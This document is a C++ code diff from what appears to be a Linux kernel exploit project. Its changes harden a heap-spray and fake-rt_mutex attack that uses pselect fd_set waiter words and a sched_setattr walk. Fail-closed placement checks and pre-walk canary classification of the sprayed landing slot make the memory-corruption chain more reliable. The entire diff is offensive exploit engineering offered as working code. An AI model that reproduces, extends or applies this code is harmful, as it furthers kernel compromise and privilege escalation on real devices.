@@ -152,6 +152,7 @@ namespace ghostlock::route::select_stack {
 #include "route/select_stack_route.h"
 #include "route/route_policy.hpp"
 #include "race/threads.hpp"
+#include "race/walk_replay.hpp"
 #include "route/tcp_zerocopy_route.h"
 #include "support/trial_log.hpp"
 
@@ -292,7 +293,11 @@ namespace ghostlock::route {
                    : kernel::PSELECT_WAITER_WORD_SHIFT;
     }
 
-    static void pselect_put_waiter_word(
+    /* pass13 (PREWALK-CANARY): placement failure is now FATAL - returns -1 and
+     * both callers abort the deposit. Previously warn-only left the fd_set
+     * incomplete while the walk was still invited: the one audited path where
+     * a route-setup failure could reach the invite without an abort. */
+    static int32_t pselect_put_waiter_word(
         select_stack::SelectStackRoute *context, int32_t words_per_set,
         int32_t waiter_word, uint64_t value, const char *name) {
         int32_t global_word = pselect_waiter_shift(context) + waiter_word;
@@ -305,7 +310,9 @@ namespace ghostlock::route {
                        "words_per_set=%d nfds=%d\n",
                        name, waiter_word, global_word, words_per_set,
                        PSELECT_ROUTE_NFDS);
+            return -1;
         }
+        return 0;
     }
 
     static void open_selected_fds(
@@ -400,6 +407,16 @@ namespace ghostlock::route {
         bool lockslot_ok = lockzero_target_enabled();
         uintptr_t lockslot = 0;
         const uintptr_t sbase = session::g_exploit_session.heap.current.base;
+        /* pass13 (PREWALK-CANARY): the active landing delta derives from the
+         * heap fields (fake_w0 = base + delta + W0_OFF). Hoisted out of the
+         * armed-slot block (single source, same formula) so the pre-walk
+         * canary below uses the identical delta in guard/spray mode too;
+         * zerocheck behavior is bit-identical. */
+        const long long plant_delta =
+                static_cast<long long>(
+                        session::g_exploit_session.heap.current.fake_w0 -
+                        sbase) -
+                static_cast<long long>(kernel::W0_OFF);
         if (lockslot_ok) {
             /* pass6.1, trial-1 H1: zero-check every candidate slot's payload
              * source windows before it is deposited (the kernel-side landing is
@@ -408,18 +425,15 @@ namespace ghostlock::route {
              * fresh slot; bounded attempts, then a fail-closed abort - never
              * proceed with a non-zero slot. */
             uintptr_t last_slot = 0;
+            /* pass13: the last rejected candidate's observed word (0 when the
+             * rejection was unmapped) - names the exhausted-attempt evidence
+             * on the mandated CANARY line below. */
+            uint64_t last_got_word = 0;
             /* pass6.5/6.6 (DIAGNOSIS10 §3, DIAGNOSIS11 §3): the slot window
              * carries the planted rt_mutex header + canary tail and must
              * MATCH the plant image (the old zero-window contract is
-             * superseded). The active landing delta derives from the heap
-             * fields (fake_w0 = base + delta + W0_OFF); the expected image
-             * comes from the same builder the planter used, and the canary
-             * surface is verified field-precisely. */
-            const long long plant_delta =
-                    static_cast<long long>(
-                            session::g_exploit_session.heap.current.fake_w0 -
-                            sbase) -
-                    static_cast<long long>(kernel::W0_OFF);
+             * superseded). The expected image comes from the same builder the
+             * planter used, and the canary surface is verified field-precisely. */
             const unsigned char *pbuf =
                     session::g_exploit_session.heap.skb_buffer.get();
             /* pass7.4 (DIAGNOSIS19 §4): the slot->index inverse and the
@@ -471,7 +485,8 @@ namespace ghostlock::route {
                             check_plant(plant_spec_for(slot, node));
                     return chk.ok ? attack::kSlotZeroOk : chk.off;
                 },
-                [&last_slot](std::uintptr_t slot, std::size_t bad_off) {
+                [&last_slot, &last_got_word](std::uintptr_t slot,
+                                             std::size_t bad_off) {
                     last_slot = slot;
                     if (bad_off == attack::kSlotZeroUnknown) {
                         pr_warning("pselect lock_slot_zerocheck=fail off=unmapped "
@@ -481,6 +496,30 @@ namespace ghostlock::route {
                         pr_warning("pselect lock_slot_zerocheck=fail off=%zu "
                                    "slot=%016zx\n",
                                    bad_off, (size_t) slot);
+                        /* pass13 (PREWALK-CANARY): name the rejected word on an
+                         * auxiliary detail line - night-1 burned four rejects
+                         * whose mismatched words were recycled-slab size fields
+                         * (0x2040/0x2080/0x20c0/0x2100) with no classification
+                         * token anywhere. Additive only: the rotation behavior
+                         * and the existing keys are untouched. Both chunk
+                         * copies carry identical local bytes (SKB_FRAG_BIAS=0),
+                         * so copy 0 at the chunk-local offset is representative. */
+                        const unsigned char *cpbuf =
+                                session::g_exploit_session.heap.skb_buffer.get();
+                        if (cpbuf != nullptr &&
+                            bad_off + 8 <= kernel::SKB_SEND_SIZE) {
+                            uint64_t got = 0;
+                            std::memcpy(&got, cpbuf + bad_off, sizeof(got));
+                            last_got_word = got;
+                            pr_warning("CANARY detail reason=slot_recycled "
+                                       "why=zerocheck-reject slot=%016zx "
+                                       "off=%zu got=%016llx signature=%s\n",
+                                       (size_t) slot, bad_off,
+                                       (unsigned long long) got,
+                                       walkreplay::canary_word_recycled(got)
+                                               ? "recycled-even-size-residue"
+                                               : "plant-mismatch");
+                        }
                     }
                 },
                 kLockSlotZeroAttempts);
@@ -514,6 +553,21 @@ namespace ghostlock::route {
             }
             support::trial_stage("lockslot_zerocheck_done");
             if (!pick.ok) {
+                /* pass13 (PREWALK-CANARY): the exhaustion abort now carries the
+                 * mandated classification line (reason=slot_recycled); the
+                 * per-reject detail lines above already named each offending
+                 * word. The abort itself (fail(37) via prepare/execute) is
+                 * unchanged - the walk is never invited. */
+                walkreplay::CanaryVerdict cv{};
+                cv.ok = false;
+                cv.reason = walkreplay::CanaryReason::SlotRecycled;
+                cv.why = "zerocheck-exhausted";
+                cv.got = last_got_word;
+                char canary_line[walkreplay::kCanaryStampCap];
+                (void) walkreplay::canary_stamp_line(
+                        canary_line, sizeof(canary_line), cv, sbase,
+                        img_span.hi);
+                pr_info("%s\n", canary_line);
                 pr_warning("pselect deposit_check mode=abort va=%016zx "
                            "class=sprayed reason=lock-slot-nonzero name=lock\n",
                            (size_t) last_slot);
@@ -737,8 +791,11 @@ namespace ghostlock::route {
             if (bad) return -1;
             for (size_t i = 0; i < std::size(words); i++) {
                 struct pselect_waiter_word *w = &words[i];
-                pselect_put_waiter_word(context, words_per_set,
-                                        w->word, w->value, w->name);
+                /* pass13: unplaceable word aborts the deposit (fail closed). */
+                if (pselect_put_waiter_word(context, words_per_set,
+                                            w->word, w->value, w->name) != 0) {
+                    return -1;
+                }
             }
             /* pass3, crash #9 instrumentation: dump the exact lock target and
              * write words placed in the fd_set so a device run confirms the
@@ -788,8 +845,59 @@ namespace ghostlock::route {
             if (bad) return -1;
             for (size_t i = 0; i < std::size(words); i++) {
                 struct pselect_waiter_word *w = &words[i];
-                pselect_put_waiter_word(context, words_per_set,
-                                        w->word, w->value, w->name);
+                /* pass13: unplaceable word aborts the deposit (fail closed). */
+                if (pselect_put_waiter_word(context, words_per_set,
+                                            w->word, w->value, w->name) != 0) {
+                    return -1;
+                }
+            }
+        }
+        /* pass13 (PREWALK-CANARY): fail-closed classification of the landing
+         * site BEFORE the walk is invited (consumer_go arm / preselect_enter).
+         * Order pinned by the plan doc: wrong_region -> slot_recycled ->
+         * foreign_neighbor, first failure wins. A bad verdict stamps the
+         * mandated [*] CANARY line (+ auxiliary detail) and aborts the attempt
+         * here, so deposit_done below implies canary pass and no
+         * sched_setattr walk is ever invited on a canary failure. Inputs are
+         * pure values + the local plant image (no kernel-read primitive;
+         * kTaskSideReaderAvailable stays false). Runs outside the consumer
+         * critical section; borrows only session/profile/kernel spans that
+         * outlive this call (no ownership transfer, no new resources). */
+        {
+            walkreplay::CanaryIn cin{};
+            cin.landed = sbase;
+            cin.img_base = img_span.lo;
+            cin.img_end = img_span.hi;
+            cin.direct_map_end = kernel::g_direct_map_end;
+            cin.plant_buf = session::g_exploit_session.heap.skb_buffer.get();
+            cin.plant_len =
+                    cin.plant_buf != nullptr ? kernel::SKB_SEND_SIZE : 0;
+            cin.payload_delta = plant_delta;
+            cin.page_base = sbase;
+            cin.slot_armed = lockslot_ok && lockslot != 0;
+            if (cin.slot_armed) {
+                /* single-source geometry (planter authority), same derivation
+                 * as the WAKETASK stash above. */
+                cin.slot_va = lockslot;
+                cin.slot_node_va =
+                        attack::slot_geometry(sbase,
+                                              attack::slot_index(sbase, lockslot))
+                                .node_va;
+            }
+            const auto canary_verdict = walkreplay::prewalk_canary(cin);
+            char canary_line[walkreplay::kCanaryStampCap];
+            (void) walkreplay::canary_stamp_line(canary_line,
+                                                 sizeof(canary_line),
+                                                 canary_verdict, sbase,
+                                                 img_span.hi);
+            pr_info("%s\n", canary_line);
+            if (!canary_verdict.ok) {
+                char canary_detail[walkreplay::kCanaryDetailCap];
+                (void) walkreplay::canary_detail_line(
+                        canary_detail, sizeof(canary_detail), canary_verdict,
+                        cin);
+                pr_warning("%s\n", canary_detail);
+                return -1;
             }
         }
         support::trial_stage("deposit_done");
